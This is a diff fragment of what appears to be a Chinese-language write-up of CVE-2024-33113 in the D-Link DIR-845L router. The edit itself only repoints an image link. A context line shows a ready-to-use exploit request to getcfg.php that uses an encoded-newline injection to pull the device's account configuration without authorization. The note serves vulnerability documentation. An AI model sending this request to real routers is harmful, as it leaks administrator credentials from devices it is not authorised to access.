@@ -8,4 +8,4 @@ CVE-2024-33113 是 D-LINK DIR-845L 路由器中的一个漏洞，允许通过 bs
 http://IP:8080/getcfg.php?a=%0A_POST_SERVICES=DEVICE.ACCOUNT%0AAUTHORIZED_GROUP=1
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406281801200.png)
+![img](images/jq9Oh202406281801200.png)
